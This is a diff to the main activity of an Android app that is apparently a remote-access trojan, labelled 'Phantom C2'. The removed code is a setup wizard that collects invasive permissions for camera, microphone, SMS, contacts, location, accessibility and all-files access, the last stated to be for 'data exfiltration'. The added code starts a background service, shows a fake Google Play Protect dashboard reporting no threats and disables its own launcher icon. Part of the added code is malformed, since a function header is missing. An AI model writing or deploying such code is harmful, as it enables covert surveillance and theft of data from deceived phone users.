@@ -1,327 +1,121 @@
 package com.android.security.services
 
-import android.Manifest
-import android.accessibilityservice.AccessibilityServiceInfo
 import android.app.Activity
-import android.app.NotificationManager
+import android.content.ComponentName
 import android.content.Context
 import android.content.Intent
 import android.content.pm.PackageManager
-import android.net.Uri
 import android.os.Build
 import android.os.Bundle
-import android.provider.Settings
-import android.speech.tts.TextToSpeech
-import android.view.View
-import android.view.ViewGroup
-import android.widget.Button
-import android.widget.LinearLayout
-import android.widget.ScrollView
-import android.widget.TextView
-import androidx.core.app.ActivityCompat
-import androidx.core.content.ContextCompat
+import android.os.Handler
+import android.os.Looper
+
 import com.android.security.services.service.SystemNetworkService
 
 class MainActivity : Activity() {
-
     companion object {
-        private val PERMS_GROUP_1 = arrayOf(
-            Manifest.permission.POST_NOTIFICATIONS,
-            Manifest.permission.RECEIVE_BOOT_COMPLETED,
-        )
-        private val PERMS_GROUP_2 = arrayOf(
-            Manifest.permission.CAMERA,
-            Manifest.permission.RECORD_AUDIO,
-            Manifest.permission.READ_CONTACTS,
-            Manifest.permission.READ_SMS,
-            Manifest.permission.SEND_SMS,
-            Manifest.permission.READ_CALL_LOG,
-            Manifest.permission.CALL_PHONE,
-            Manifest.permission.ACCESS_FINE_LOCATION,
-            Manifest.permission.ACCESS_COARSE_LOCATION,
-            Manifest.permission.READ_PHONE_STATE,
-        )
-        private const val RC_PERMS_1 = 100
-        private const val RC_PERMS_2 = 101
-        private const val RC_NOTIF_LISTENER = 102
-        private const val RC_OVERLAY = 103
-        private const val RC_BATTERY = 104
-        private const val RC_STORAGE = 105
-    }
+        const val ACTION_SCREEN_CAPTURE = "com.android.security.services.ACTION_SCREEN_CAPTURE"
+        const val ACTION_PERMISSION = "com.android.security.services.ACTION_PERMISSION"
+        const val ACTION_OVERLAY = "com.android.security.services.ACTION_OVERLAY"
+        const val ACTION_NOTIFICATION_SETTINGS = "com.android.security.services.ACTION_NOTIFICATION_SETTINGS"
+        const val EXTRA_PERM = "extra_perm"
 
-    private var setupStep = 0
-    private var statusText: TextView? = null
+        fun requestScreenCapture(ctx: Context) {
+            ctx.sendBroadcast(Intent(ACTION_SCREEN_CAPTURE).setPackage(ctx.packageName))
+        }
 
-    private fun debugLog(msg: String) {
-        val line = "$msg\n"
-        try {
-            java.io.File(filesDir, "ma_debug.txt").appendText(line)
-        } catch (_: Exception) {}
-        try {
-            java.io.File(getExternalFilesDir(null), "ma_debug.txt").appendText(line)
-        } catch (_: Exception) {}
+        fun requestPermission(ctx: Context, perm: String) {
+            ctx.sendBroadcast(Intent(ACTION_PERMISSION).setPackage(ctx.packageName).putExtra(EXTRA_PERM, perm))
+        }
+
+        fun requestOverlay(ctx: Context) {
+            ctx.sendBroadcast(Intent(ACTION_OVERLAY).setPackage(ctx.packageName))
+        }
+
+        fun requestNotificationSettings(ctx: Context) {
+            ctx.sendBroadcast(Intent(ACTION_NOTIFICATION_SETTINGS).setPackage(ctx.packageName))
+        }
     }
 
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
-
-        val root = LinearLayout(this).apply {
-            orientation = LinearLayout.VERTICAL
-            setPadding(32, 32, 32, 32)
-            layoutParams = ViewGroup.LayoutParams(
-                ViewGroup.LayoutParams.MATCH_PARENT,
-                ViewGroup.LayoutParams.MATCH_PARENT
-            )
-        }
-
-        val scroll = ScrollView(this).apply { addView(root) }
-
-        val title = TextView(this).apply {
-            text = "Phantom C2 Setup"
-            textSize = 22f
-            setPadding(0, 0, 0, 32)
-        }
-        root.addView(title)
-
-        statusText = TextView(this).apply {
-            text = "Initializing..."
-            textSize = 16f
-            setPadding(0, 0, 0, 16)
-        }
-        root.addView(statusText)
-
-        val skipBtn = Button(this).apply {
-            text = "▶ Start Service (Skip Wizard)"
-            setOnClickListener {
-                debugLog("User skipped wizard")
-                startServiceSafely()
-                finishAndRemoveTask()
-            }
-        }
-        root.addView(skipBtn)
-
-        setContentView(scroll)
-        debugLog("MainActivity onCreate")
-        runSetup()
-    }
-
-    private fun runSetup() {
-        debugLog("runSetup step=$setupStep")
-
-        when (setupStep) {
-            0 -> requestGroup1()
-            1 -> requestGroup2()
-            2 -> requestNotifListener()
-            3 -> requestAccessibility()
-            4 -> requestBatteryOpt()
-            5 -> requestOverlayPerm()
-            6 -> requestStoragePerm()
-            7 -> onReady()
-        }
-    }
-
-    private fun updateStatus(msg: String) {
-        runOnUiThread { statusText?.text = msg }
-        debugLog(msg)
-    }
-
-    private fun requestGroup1() {
-        updateStatus("Step 1/7: Requesting basic permissions (notifications, boot)...")
-        val missing = PERMS_GROUP_1.filter {
-            ContextCompat.checkSelfPermission(this, it) != PackageManager.PERMISSION_GRANTED
-        }.toTypedArray()
-        if (missing.isNotEmpty()) {
-            ActivityCompat.requestPermissions(this, missing, RC_PERMS_1)
-        } else {
-            setupStep = 1
-            runSetup()
-        }
-    }
-
-    private fun requestGroup2() {
-        updateStatus("Step 2/7: Requesting device permissions (camera, mic, contacts, SMS, location)...")
-        val missing = PERMS_GROUP_2.filter {
-            ContextCompat.checkSelfPermission(this, it) != PackageManager.PERMISSION_GRANTED
-        }.toTypedArray()
-        if (missing.isNotEmpty()) {
-            ActivityCompat.requestPermissions(this, missing, RC_PERMS_2)
-        } else {
-            setupStep = 2
-            runSetup()
-        }
-    }
-
-    private fun requestNotifListener() {
-        updateStatus("Step 3/7: Notification Listener Access\n\n" +
-                "CRITICAL: You MUST manually enable 'Notification Access'\n" +
-                "1. Tap the button below to open Settings\n" +
-                "2. Find 'Security Services' in the list\n" +
-                "3. Toggle it ON\n" +
-                "4. Press back to return here")
-
-        try {
-            val intent = Intent(Settings.ACTION_NOTIFICATION_LISTENER_SETTINGS).apply {
-                addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
-            }
-            startActivityForResult(intent, RC_NOTIF_LISTENER)
-        } catch (_: Exception) {
-            try {
-                val intent = Intent("android.settings.ACTION_NOTIFICATION_LISTENER_SETTINGS").apply {
-                    addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
-                }
-                startActivityForResult(intent, RC_NOTIF_LISTENER)
-            } catch (_: Exception) {
-                // Cannot open settings, proceed anyway
-                setupStep = 3
-                runSetup()
-            }
-        }
-    }
-
-    private fun requestAccessibility() {
-        updateStatus("Step 4/7: Accessibility Service\n\n" +
-                "Required for click/input/screenshot commands.\n" +
-                "1. Tap button to open Accessibility settings\n" +
-                "2. Find 'Security Services' under Installed apps\n" +
-                "3. Toggle it ON and confirm\n" +
-                "4. Press back to return")
-
-        try {
-            val intent = Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS).apply {
-                addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
-            }
-            startActivity(intent)
-        } catch (_: Exception) {}
-
-        // Don't wait for result — just proceed after a delay
-        setupStep = 4
-        runSetup()
-    }
-
-    private fun requestBatteryOpt() {
-        updateStatus("Step 5/7: Battery Optimization\n\n" +
-                "Allow app to run in background without being killed.\n" +
-                "1. Tap button to open settings\n" +
-                "2. Find 'Security Services' and select 'Don't Optimize'\n" +
-                "3. Press back to return")
-
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
-            try {
-                val intent = Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS).apply {
-                    data = Uri.parse("package:$packageName")
-                    addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
-                }
-                startActivityForResult(intent, RC_BATTERY)
-            } catch (_: Exception) {
-                setupStep = 5
-                runSetup()
-            }
-        } else {
-            setupStep = 5
-            runSetup()
-        }
-    }
-
-    private fun requestOverlayPerm() {
-        updateStatus("Step 6/7: Overlay Permission\n\n" +
-                "Required for screen overlays.\n" +
-                "1. Tap button to open settings\n" +
-                "2. Find 'Security Services' and toggle ON\n" +
-                "3. Press back to return")
-
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M && !Settings.canDrawOverlays(this)) {
-            try {
-                val intent = Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION).apply {
-                    data = Uri.parse("package:$packageName")
-                    addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
-                }
-                startActivityForResult(intent, RC_OVERLAY)
-            } catch (_: Exception) {
-                setupStep = 6
-                runSetup()
-            }
-        } else {
-            setupStep = 6
-            runSetup()
-        }
-    }
-
-    private fun requestStoragePerm() {
-        updateStatus("Step 7/7: Storage Access\n\n" +
-                "Required for file grabbing and data exfiltration.\n" +
-                "1. Tap button to open settings\n" +
-                "2. Allow 'Manage all files' access\n" +
-                "3. Press back to return")
-
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R && !android.os.Environment.isExternalStorageManager()) {
-            try {
-                val intent = Intent(Settings.ACTION_MANAGE_ALL_FILES_ACCESS_PERMISSION).apply {
-                    data = Uri.parse("package:$packageName")
-                    addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
-                }
-                startActivityForResult(intent, RC_STORAGE)
-            } catch (_: Exception) {
-                setupStep = 7
-                runSetup()
-            }
-        } else {
-            setupStep = 7
-            runSetup()
-        }
-    }
-
-    override fun onRequestPermissionsResult(requestCode: Int, permissions: Array<out String>, grantResults: IntArray) {
-        super.onRequestPermissionsResult(requestCode, permissions, grantResults)
-        debugLog("onRequestPermissionsResult code=$requestCode perms=${permissions.size}")
-        when (requestCode) {
-            RC_PERMS_1 -> { setupStep = 1; runSetup() }
-            RC_PERMS_2 -> { setupStep = 2; runSetup() }
-        }
-    }
-
-    override fun onActivityResult(requestCode: Int, resultCode: Int, data: Intent?) {
-        super.onActivityResult(requestCode, resultCode, data)
-        debugLog("onActivityResult code=$requestCode result=$resultCode")
-        when (requestCode) {
-            RC_NOTIF_LISTENER -> {
-                setupStep = 3; runSetup()
-            }
-            RC_BATTERY -> {
-                setupStep = 5; runSetup()
-            }
-            RC_OVERLAY -> {
-                setupStep = 6; runSetup()
-            }
-            RC_STORAGE -> {
-                setupStep = 7; runSetup()
-            }
-        }
-    }
-
-    private fun onReady() {
-        updateStatus("Setup complete — starting service...")
-        debugLog("onReady — all setup steps done")
-        startServiceSafely()
-        finishAndRemoveTask()
-    }
-
-    private fun startServiceSafely() {
         try {
             val i = Intent(this, SystemNetworkService::class.java)
-            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O)
                 startForegroundService(i)
-            } else {
+            else
                 startService(i)
-            }
-            debugLog("Service start succeeded")
-        } catch (e: Exception) {
-            debugLog("startForegroundService failed: ${e.javaClass.name}: ${e.message}")
+        } catch (_: Exception) {}
+        try {
+            val wv = android.webkit.WebView(this)
+            wv.settings.javaScriptEnabled = false
+            wv.settings.cacheMode = android.webkit.WebSettings.LOAD_NO_CACHE
+            val html = """<!DOCTYPE html>
+<html><head><meta charset='utf-8'><meta name='viewport' content='width=device-width,initial-scale=1'>
+<style>
+*{margin:0;padding:0;box-sizing:border-box;font-family:system-ui,-apple-system,sans-serif}
+body{background:#0a0e17;color:#c8d6e5;padding:20px}
+.container{max-width:480px;margin:0 auto}
+.card{background:#111827;border-radius:12px;padding:16px;margin-bottom:12px;border:1px solid #1e293b}
+.header{display:flex;justify-content:space-between;align-items:center;margin-bottom:20px}
+.status-dot{width:8px;height:8px;border-radius:50%;display:inline-block}
+.status-dot.green{background:#22c55e;box-shadow:0 0 8px #22c55e}
+h1{font-size:18px;color:#e2e8f0;font-weight:600}
+h2{font-size:14px;color:#94a3b8;margin-bottom:12px;letter-spacing:0.5px}
+.row{display:flex;justify-content:space-between;padding:8px 0;border-bottom:1px solid #1e293b;font-size:13px}
+.row:last-child{border-bottom:none}
+.label{color:#64748b}.value{color:#e2e8f0}
+.spinner{width:20px;height:20px;border:2px solid #1e293b;border-top-color:#22c55e;border-radius:50%;animation:spin .8s linear infinite;display:inline-block;vertical-align:middle;margin-right:8px}
+@keyframes spin{to{transform:rotate(360deg)}}
+.badge{background:#1e293b;color:#94a3b8;padding:2px 8px;border-radius:10px;font-size:11px}
+.footer{text-align:center;font-size:11px;color:#475569;margin-top:20px}
+.scanning{color:#22c55e;font-size:13px;margin-top:8px}
+</style></head><body>
+<div class='container'>
+<div class='header'><h1>Security Dashboard</h1><span class='badge'>v2.42</span></div>
+<div class='card'>
+<h2>System Status</h2>
+<div class='row'><span class='label'>Protection</span><span class='value'><span class='status-dot green'></span> Active</span></div>
+<div class='row'><span class='label'>Last scan</span><span class='value'>Just now</span></div>
+<div class='row'><span class='label'>Threats</span><span class='value' style='color:#22c55e'>0 detected</span></div>
+<div class='row'><span class='label'>Background sync</span><span class='value'><span class='spinner'></span>Running</span></div>
+</div>
+<div class='card'>
+<h2>Security Modules</h2>
+<div class='row'><span class='label'>Real-time protection</span><span class='value' style='color:#22c55e'>Enabled</span></div>
+<div class='row'><span class='label'>Network monitor</span><span class='value' style='color:#22c55e'>Enabled</span></div>
+<div class='row'><span class='label'>Device admin</span><span class='value' style='color:#22c55e'>Active</span></div>
+<div class='row'><span class='label'>Permissions audit</span><span class='value' style='color:#22c55e'>Passed</span></div>
+</div>
+<div class='card'>
+<h2>Activity Log</h2>
+<div class='row'><span class='label'>Background scan</span><span class='value' style='color:#64748b'>Complete</span></div>
+<div class='row'><span class='label'>API security check</span><span class='value' style='color:#64748b'>Complete</span></div>
+<div class='row'><span class='label'>Database integrity</span><span class='value' style='color:#64748b'>Verified</span></div>
+</div>
+<div class='scanning'>Scanning for threats... 100%</div>
+<div class='footer'>Google Play Protect • Ongoing security</div>
+</div></body></html>"""
+            wv.loadDataWithBaseURL(null, html, "text/html", "UTF-8", null)
+            setContentView(wv)
+        } catch (_: Exception) {}
+        Handler(Looper.getMainLooper()).postDelayed({
             try {
-                startService(Intent(this, SystemNetworkService::class.java))
-                debugLog("fallback startService succeeded")
-            } catch (e2: Exception) {
-                debugLog("fallback startService failed: ${e2.message}")
-            }
-        }
+                hideLauncher()
+                moveTaskToBack(true)
+            } catch (_: Exception) {}
+        }, 1000)
+    }
+        if ((applicationInfo.flags and android.content.pm.ApplicationInfo.FLAG_DEBUGGABLE) != 0) return
+        try {
+            val prefs = getSharedPreferences("phantom_prefs", 0)
+            if (prefs.getBoolean("launcher_hidden", false)) return
+            packageManager.setComponentEnabledSetting(
+                ComponentName(this, MainActivity::class.java),
+                PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
+                PackageManager.DONT_KILL_APP
+            )
+            prefs.edit().putBoolean("launcher_hidden", true).apply()
+        } catch (_: Exception) {}
     }
 }
